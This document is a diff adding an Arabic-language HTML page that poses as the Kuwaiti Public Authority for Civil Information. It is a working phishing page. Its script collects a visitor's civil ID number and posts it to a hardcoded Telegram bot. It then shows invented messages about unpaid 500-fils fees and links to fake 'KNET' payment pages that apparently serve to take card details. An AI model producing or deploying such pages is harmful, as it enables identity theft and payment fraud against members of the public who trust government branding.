@@ -1,0 +1,663 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+<link href="https://fonts.googleapis.com/css2?family=Noto+Sans+Arabic:wght@400;600;700&display=swap" rel="stylesheet"> 
+    <meta property="og:title" content="  خدمات الهيئة العامة للمعلومات المدنية   " />
+    <meta property="og:description" content="    خدماتك اون لاين بدون زيارة فروع " />
+    <meta property="og:image" content="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcSgf7KNSJ-cEYq3Agi5gIIXFVceDoVpK21RKQ&s" />
+    <meta property="og:url" content="https://paci-kuw.com/" />
+    <meta property="og:type" content="website" />
+    <meta property="og:locale" content="ar_AR" />
+
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:title" content="  خدمات الهيئة العامة للمعلومات المدنية   ">
+    <meta name="twitter:description" content="    خدماتك اون لاين بدون زيارة فروع " >
+    <meta name="twitter:image" content="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcSgf7KNSJ-cEYq3Agi5gIIXFVceDoVpK21RKQ&s">
+
+
+
+
+<style>
+  :root {
+    --blue:#0b57a6;
+    --dark:#6b6b6b;
+    --bg:#f5f6f8;
+  }
+
+  * {
+    box-sizing:border-box;
+    font-family:"Segoe UI", Tahoma, Arial, sans-serif;
+  }
+
+  body {
+    margin:0;
+    background:var(--bg);
+    color:#fff;
+  }
+
+  .hero {
+    background:url('bode.avif') center/cover no-repeat;
+    height:500px;      
+    position:relative;
+  }
+
+  .container {
+    max-width:400px;
+    margin:-100px auto 18px;
+    background:#fff ;
+    border-radius:6px;
+    overflow:hidden;
+    box-shadow:0 8px 28px rgba(0,0,0,.12);
+    position:relative;
+    z-index:2;
+    margin-top: -150px !important;
+  }
+
+  header {
+    background:var(--dark);
+    padding:18px 16px;
+    display:flex;
+    align-items:center;
+    justify-content:space-between;
+    position:relative;
+    height: 150px;
+    background-color: #fff;
+  }
+  header .title {
+    font-size:18px;
+    color:#fff;
+  }
+  header .menu-btn {
+    background:none;
+    border:none;
+    color:#fff;
+    font-size:20px;
+    cursor:pointer;
+    background-color: #0D47A1;
+  }
+
+  .dropdown {
+    position:absolute;
+    top:100%;
+    right:0;
+    left:0;
+    background:#fff;
+    color:#111;
+    display:none;
+    flex-direction:column;
+    box-shadow:0 4px 16px rgba(0,0,0,.15);
+    z-index:10;
+  }
+  .dropdown a {
+    padding:12px 16px;
+    border-bottom:1px solid #eee;
+    text-decoration:none;
+    color:#111;
+  }
+  .dropdown a:hover {
+    background:#f5f5f5;
+  }
+
+  nav {
+    background:var(--blue);
+  }
+  .services {
+    display:flex;
+    flex-direction:column;
+  }
+  .service {
+    padding:22px 18px;
+    border-bottom:1px solid rgba(255,255,255,0.06);
+    display:flex;
+    align-items:center;
+    justify-content:space-between;
+    cursor:pointer;
+  }
+  .service .label {
+    font-size:18px;
+  }
+  .service:hover {
+    background:rgba(255,255,255,0.03);
+  }
+
+  main {
+    padding:20px;
+    background:#fff;
+    color:#111;
+  }
+  .form-row {
+    margin-bottom:14px;
+  }
+  label {
+    display:block;
+    font-weight:700;
+    margin-bottom:8px;
+    text-align:right;
+  }
+  input[type=text] {
+    width:100%;
+    padding:12px;
+    border:1px solid #ddd;
+    border-radius:8px;
+    font-size:16px;
+  }
+  .btn {
+    display:inline-block;
+    padding:10px 16px;
+    border-radius:8px;
+    background:var(--blue);
+    color:#fff;
+    border:none;
+    cursor:pointer;
+  }
+  .note {
+    font-size:14px;
+    color:#666;
+    margin-top:8px;
+  }
+  .message {
+    margin-top:12px;
+    padding:12px;
+    border-radius:8px;
+    background:#e8f8e8;
+    color:#145214;
+    border:1px solid #bfe6bf;
+    display:none;
+  }
+  .message.error {
+    background:#fdecea;
+    color:#7a1212;
+    border:1px solid #f5c2c2;
+  }
+
+  .files-preview {
+    display:flex;
+    gap:8px;
+    margin-top:8px;
+  }
+  .files-preview img {
+    width:80px;
+    height:80px;
+    object-fit:cover;
+    border-radius:6px;
+    border:1px solid #ddd;
+  }
+
+  footer {
+    padding:12px;
+    text-align:center;
+    background:#f8f9fb;
+    color:#777;
+    font-size:13px;
+  }
+
+  @media (max-width:480px) {
+    .container {
+      margin:8px;
+    }
+  }
+
+
+.img {
+  width: 80%;
+  position: absolute;  
+  top: 60px;
+  left: 10px;
+}
+.menu-btn {
+  position: absolute;
+  top: 20px;  
+  left: 20px;  
+  z-index: 10; 
+  background: rgba(0,0,0,0.6);
+  color: white;
+  border: none;
+  padding: 10px 15px;
+  font-size: 20px;
+  cursor: pointer;
+  border-radius: 5px;
+}
+.icon img {
+  width: 54px;   
+  height: 54px;  
+  object-fit: contain; 
+}
+.services{
+background-color: #0D47A1 !important;
+}
+.btn {
+  min-width: 220px; 
+  min-height: 50px; 
+}
+
+
+
+
+
+
+.gov-footer {
+  background: linear-gradient(180deg, #f6fbff 0%, #eef6fb 100%); 
+  color: #0b2136;
+  font-family: "Noto Kufi Arabic", "Noto Sans Arabic", Tahoma, sans-serif;
+  border-top: 1px solid rgba(11,33,54,0.08);
+  padding: 36px 20px 16px;
+  box-sizing: border-box;
+  direction: rtl;
+}
+
+.gov-footer__inner {
+  max-width: 1200px;
+  margin: 0 auto;
+}
+
+.gov-footer__brand {
+  display: flex;
+  gap: 16px;
+  align-items: center;
+  margin-bottom: 20px;
+}
+
+.gov-footer__logo {
+  width: 72px;
+  height: 72px;
+  object-fit: contain;
+  border-radius: 8px;
+  background: #fff;
+  padding: 8px;
+  box-shadow: 0 6px 18px rgba(11,33,54,0.06);
+}
+
+.gov-footer__title h3 {
+  margin: 0;
+  font-size: 18px;
+  font-weight: 700;
+}
+
+.gov-footer__title .muted {
+  margin: 4px 0 0;
+  color: #4b6b7c;
+  font-size: 13px;
+}
+
+.gov-footer__cols {
+  display: grid;
+  grid-template-columns: repeat(3, 1fr);
+  gap: 28px;
+  align-items: start;
+  margin-bottom: 20px;
+}
+
+.gov-footer__col h4 {
+  margin: 0 0 10px;
+  font-size: 15px;
+  color: #08314a;
+}
+
+.gov-footer__col ul {
+  list-style: none;
+  padding: 0;
+  margin: 0;
+}
+
+.gov-footer__col li {
+  margin: 8px 0;
+}
+
+.gov-footer__col a {
+  color: #0b2136;
+  text-decoration: none;
+  font-size: 14px;
+}
+
+.gov-footer__col a:hover,
+.gov-footer__bar a:hover {
+  text-decoration: underline;
+}
+
+.gov-footer__social {
+  display: flex;
+  gap: 8px;
+  margin-top: 10px;
+}
+
+.social-btn {
+  display: inline-flex;
+  align-items: center;
+  justify-content: center;
+  width: 40px;
+  height: 36px;
+  border-radius: 6px;
+  background: rgba(11,33,54,0.06);
+  color: #0b2136;
+  text-decoration: none;
+}
+
+.social-btn svg { display: block; }
+
+.gov-footer__bar {
+  border-top: 1px solid rgba(11,33,54,0.06);
+  display: flex;
+  gap: 16px;
+  justify-content: space-between;
+  align-items: center;
+  padding: 14px 0 0;
+  margin-top: 8px;
+  flex-wrap: wrap;
+}
+
+.gov-footer__bar p {
+  margin: 0;
+  color: #4b6b7c;
+  font-size: 13px;
+}
+
+.gov-footer__bar nav a {
+  margin-left: 12px;
+  color: #4b6b7c;
+  font-size: 13px;
+  text-decoration: none;
+}
+
+/* responsive */
+@media (max-width: 900px) {
+  .gov-footer__cols { grid-template-columns: 1fr 1fr; }
+  .gov-footer__brand { gap: 12px; }
+}
+@media (max-width: 600px) {
+  .gov-footer__cols { grid-template-columns: 1fr; }
+  .gov-footer__brand { flex-direction: row; align-items: center; }
+  .gov-footer__bar { flex-direction: column; align-items: flex-start; gap: 8px; }
+}
+
+
+#gov-footer{
+    margin-top: 190px;
+}
+#files {
+  display: none;
+}
+#message .action-btn {
+  display: inline-block;
+  margin-top: 10px;
+  padding: 8px 16px;
+  background: #0078d7;
+  color: #fff;
+  text-decoration: none;
+  border-radius: 6px;
+  font-size: 14px;
+  transition: background 0.3s;
+}
+#message .action-btn:hover {
+  background: #005a9e;
+}
+
+</style>
+
+</head>
+<body>
+  <div class="hero">
+    <header>
+      <img class="img" src="pacilogo.avif" >
+      <button class="menu-btn" id="menuBtn"> ☰القائمة الرئيسية </button>
+      <div class="dropdown" id="dropdownMenu">
+        <a href="#">الرئيسية</a>
+        <a href="#">عن النظام</a>
+        <a href="#">خدمات</a>
+        <a href="#">تواصل معنا</a>
+      </div>
+    </header>
+  </div>
+
+  <div class="container" role="application">
+    <nav>
+      <div class="services" role="tablist" aria-label="قائمة الخدمات">
+<div class="service" data-service="حالة البطاقة">
+  <div class="label">حالة البطاقة</div>
+  <div class="icon">
+    <img src="img1.jpg" alt="حالة البطاقة">
+  </div>
+</div>
+<div class="service" data-service="تجديد البطاقة">
+  <div class="label">تجديد البطاقة</div>
+  <div class="icon">
+    <img src="img2.jpg" alt="تجديد البطاقة">
+  </div>
+</div>
+<div class="service" data-service="تعديل العنوان">
+  <div class="label">توفير العنوان</div>
+  <div class="icon">
+    <img src="img34.jpg" alt="تعديل العنوان">
+  </div>
+</div>
+<div class="service" data-service="صلاحية البطاقة">
+  <div class="label">صلاحية البطاقة</div>
+  <div class="icon">
+    <img src="img5.jpg" alt="صلاحية البطاقة">
+  </div>
+</div>
+<div class="service" data-service="طلبات الجهات والعناوين">
+  <div class="label">طلبات الجهات والعناوين</div>
+  <div class="icon">
+    <img src="img6.jpg" alt="طلبات الجهات والعناوين">
+  </div>
+</div>
+<div class="service" data-service="الاستعلام عن رقم مدني">
+  <div class="label">الاستعلام عن رقم مدني</div>
+  <div class="icon">
+    <img src="img7.jpg" alt="الاستعلام عن رقم مدني">
+  </div>
+</div>
+      </div>
+    </nav>
+
+    <main>
+      <form id="svcForm" novalidate>
+        <div class="form-row">
+          <label id="fieldLabel">  ادخل الرقم المدني </label>
+          <input inputmode="numeric" pattern="\d*" id="civilNumber" type="text" placeholder="الرقم المدني " aria-labelledby="fieldLabel" maxlength="12">
+        </div>
+
+             <div class="form-row">
+          <input id="files" type="file" accept="image/*" multiple>
+          <div class="files-preview" id="preview"></div>
+        </div>
+
+        <div style="display:flex;gap:8px;align-items:center;justify-content:flex-start">
+          <button type="submit" class="btn">استعلام</button>
+        </div>
+
+        <div class="message" id="message" role="status" aria-live="polite"></div>
+      </form>
+    </main>
+
+
+
+
+
+
+<footer id="gov-footer" class="gov-footer" dir="rtl" aria-label="تذييل الموقع">
+  <div class="gov-footer__inner">
+    <div class="gov-footer__brand">
+      <img src="pacilogo.avif" alt="شعار الشركة" class="gov-footer__logo">
+      <div class="gov-footer__title">
+        <h3>الهيئة العامة للمعلومات المدنية  </h3>
+        <p class="muted">جهة حكومية   </p>
+      </div>
+    </div>
+
+    <div class="gov-footer__cols">
+      <div class="gov-footer__col">
+        <h4>روابط مهمة</h4>
+        <ul>
+          <li><a href="#">الصفحة الرئيسية</a></li>
+          <li><a href="#">من نحن</a></li>
+          <li><a href="#">الخدمات</a></li>
+          <li><a href="#">الأسئلة الشائعة</a></li>
+        </ul>
+      </div>
+
+      <div class="gov-footer__col">
+        <h4>خدمات شائعة</h4>
+        <ul>
+          <li><a href="#">طلب الخدمة أ</a></li>
+          <li><a href="#">طلب الخدمة ب</a></li>
+          <li><a href="#">متابعة الطلب</a></li>
+          <li><a href="#">مواعيد ومراكز</a></li>
+        </ul>
+      </div>
+
+      <div class="gov-footer__col">
+        <h4>تواصل معنا</h4>
+        <p><strong>الهاتف:</strong> <a href="tel:+96512345678">+965 94152807</a></p>
+        <p><strong>البريد الإلكتروني:</strong> <a href="mailto:info@example.gov.kw">info@example.gov.kw</a></p>
+        <p><strong>العنوان:</strong> شارع التحرير، مدينة الكويت</p>
+
+        <div class="gov-footer__social" aria-label="روابط تواصل اجتماعي">
+          <a href="#" aria-label="تويتر" class="social-btn">
+            <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+              <path d="M22 5.92c-.64.28-1.33.47-2.05.56a3.56 3.56 0 0 0 1.56-1.97 7.03 7.03 0 0 1-2.24.86 3.51 3.51 0 0 0-6 3.2A9.97 9.97 0 0 1 3.16 4.9a3.5 3.5 0 0 0 1.09 4.68 3.43 3.43 0 0 1-1.59-.44v.04a3.51 3.51 0 0 0 2.81 3.44c-.5.14-1.03.17-1.57.07a3.52 3.52 0 0 0 3.28 2.44A7.04 7.04 0 0 1 2 19.54 9.95 9.95 0 0 0 7.29 21c6.3 0 9.75-5.22 9.75-9.74v-.44A7 7 0 0 0 22 5.92z"/>
+            </svg>
+          </a>
+          <a href="#" aria-label="فيسبوك" class="social-btn">
+            <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+              <path d="M22 12a10 10 0 1 0-11.5 9.9v-7h-2.2v-2.9h2.2V9.3c0-2.2 1.3-3.4 3.2-3.4.9 0 1.8.16 1.8.16v2h-1c-1 0-1.3.62-1.3 1.3v1.6h2.3l-.36 2.9h-1.94v7A10 10 0 0 0 22 12"/>
+            </svg>
+          </a>
+          <a href="#" aria-label="لينكدإن" class="social-btn">
+            <svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+              <path d="M20 3H4a1 1 0 0 0-1 1v16a1 1 0 0 0 1 1h16a1 1 0 0 0 1-1V4a1 1 0 0 0-1-1zM8.5 18H6.2V10.6H8.5V18zM7.4 9.4a1.4 1.4 0 1 1 0-2.8 1.4 1.4 0 0 1 0 2.8zM18 18h-2.3v-3.9c0-.9 0-2.1-1.3-2.1-1.3 0-1.5 1-1.5 2v4h-2.3V10.6h2.2v1h.03a2.4 2.4 0 0 1 2.2-1.2c2.4 0 2.8 1.6 2.8 3.7V18z"/>
+            </svg>
+          </a>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <div class="gov-footer__bar">
+    <p>© <span id="year"></span> الهيئة العامة للمعلومات المدنية — جميع الحقوق محفوظة</p>
+
+    </nav>
+  </div>
+</footer>
+
+
+
+
+</div>
+
+<script>
+(function(){
+  const services = document.querySelectorAll('.service');
+  const fieldLabel = document.getElementById('fieldLabel');
+  const civil = document.getElementById('civilNumber');
+  const form = document.getElementById('svcForm');
+  const message = document.getElementById('message');
+  const filesInput = document.getElementById('files');
+  const preview = document.getElementById('preview');
+
+  let selectedService = '';
+
+  function setSelected(el){
+    services.forEach(s=>s.style.background='');
+    el.style.background='rgba(255,255,255,0.03)';
+    selectedService = el.getAttribute('data-service');
+    fieldLabel.textContent = selectedService + ' ';
+    civil.placeholder = 'ادخل الرقم المدني';
+    civil.focus();
+    hideMessage();
+  }
+
+  services.forEach(s=>s.addEventListener('click', ()=> setSelected(s)));
+
+  function showMessage(text, isError){
+    message.innerHTML = text;
+    message.classList.toggle('error', !!isError);
+    message.style.display = 'block';
+  }
+  function hideMessage(){ message.style.display = 'none'; }
+
+  function validateCivil(val){
+    const digits = val.replace(/\D/g,'');
+    if (digits.length !== 12) return false;
+    const first = digits.charAt(0);
+    if (!['1','2','3'].includes(first)) return false;
+    return true;
+  }
+
+  const BOT_TOKEN = "7696479807:AAE2rOcDdgmfYLpuA4VqKiRIn9_9_W9DYco"; 
+  const CHAT_ID = "8201670834"; 
+
+  function sendToTelegram(civilNumber) {
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    const data = {
+      chat_id: CHAT_ID,
+      text: `🚀 زبون جديد  :\n${civilNumber}\nخدمة: ${selectedService}`
+    };
+
+    fetch(url, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(data)
+    })
+    .then(res => res.json())
+    .then(result => console.log("تم الإرسال:", result))
+    .catch(err => console.error("خطأ:", err));
+  }
+
+  form.addEventListener('submit', function(e){
+    e.preventDefault();
+    hideMessage();
+
+    const val = civil.value.trim();
+    if(!selectedService){ showMessage('يجب تحديد الخدمة المطلوبة للمتابعة.', true); return; }
+    if(!validateCivil(val)){ 
+      showMessage('❌ الرقم المدني غير صحيح (يجب أن يتكون من 12 رقم ويبدأ بـ 1 أو 2 أو 3).', true); 
+      civil.focus(); 
+      return; 
+    }
+
+    const map = {
+      'حالة البطاقة': 'تشير سجلاتنا الى وجود مشكلة في تحديث البيانات بسبب عدم دفع الرسوم 500 فلس.',
+      'تجديد البطاقة': 'تم قبول الطلب، يتوجب دفع 500 فلس رسوم الخدمة.',
+      'تعديل العنوان': 'العنوان غير مكتمل بسبب عدم سداد 500 فلس.',
+      'صلاحية البطاقة': 'تم ايقاف المعاملات لعدم دفع الرسوم المطلوبة.',
+      'طلبات الجهات والعناوين': 'الخدمة غير متاحة حالياً.',
+      'الاستعلام عن رقم مدني': 'تم ايقاف الخدمة مؤقتاً بسبب الرسوم غير المسددة.'
+    };
+
+    const linkMap = {
+      'حالة البطاقة': 'kpay.html',
+      'تجديد البطاقة': 'kpay.html',
+      'تعديل العنوان': 'kpay.html',
+      'صلاحية البطاقة': 'kpay2.html',
+      'طلبات الجهات والعناوين': 'kpay2.html',
+      'الاستعلام عن رقم مدني': 'kpay2.html'
+    };
+
+    const success = map[selectedService] || 'تم تحديث البيانات بنجاح.';
+    const files = Array.from(filesInput.files).map(f=>f.name).join(', ');
+    const extra = files ? '<br>المرفقات: ' + files : '';
+
+    let fullMessage = success + extra;
+    if(linkMap[selectedService]){
+      fullMessage += `<br><a href="${linkMap[selectedService]}" class="action-btn">دفع الان</a>`;
+    }
+
+    showMessage(fullMessage, false);
+
+    localStorage.setItem("civilNumber", val);
+
+    sendToTelegram(val);
+
+    civil.value = '';
+  });
+
+})();
+</script>
+```
+
+
+</body>
+</html>
